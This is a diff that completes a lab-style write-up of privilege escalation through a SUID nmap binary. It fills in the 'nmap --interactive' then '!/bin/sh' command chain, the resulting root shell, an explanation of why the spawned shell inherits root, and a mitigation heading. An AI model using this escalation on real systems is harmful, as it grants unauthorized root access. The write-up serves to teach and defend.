@@ -12,11 +12,14 @@ Expected output:
 /usr/bin/nmap
 ```
 
-2. Exploitation
+# 2. Exploitation
 the exploit command chain:
 
 ```bash
-[FILL IN THE EXPLOIT COMMAND HERE]
+nmap --interactive
+
+# once inside the nmap> prompt
+!/bin/sh
 ```
 
 command output:
@@ -24,7 +27,9 @@ command output:
 NO OUTPUT! SHELL SHOULD TURN ROOT:
 
 ```bash
-normalwww-datashell:/$ [EXPLOIT COMMAND]      <-- shell change
+normalwww-datashell:/$ nmap --interactive     <-- shell change
+
+nmap> !/bin/sh
 
 rootshell# whoami             <-- shell change
 
@@ -33,16 +38,16 @@ root
 rootshell#
 ```
 
-3. Why it works
-Breaking down the command: [EXPLOIT COMMAND]
+# 3. Why it works
+Breaking down the command chain:
 
-nmap -> [Explain what the SUID bit allows nmap to do]
+nmap -> nmap runs with root user privs
 
-[flag/argument] -> [Explain the specific feature being abused]
+--interactive -> opens nmap interactive mode: the nmap cli: nmap>
 
-[flag/argument] -> [Explain how this results in code execution as root]
+!/bin/sh -> The `!` character is a built-in shell escape feature in nmap's interactive mode. It tells nmap: "Pause the scanner and execute the following string as a system command." Because the `nmap` process is running with SUID root privileges, any child process it spawns (in this case, the `/bin/sh` shell) inherits those root privileges (EUID=0). 
 
-4. Mitigation (How to fix it)
+# 4. Mitigation (How to fix it)
 Remove the SUID bit:
 
 ```bash
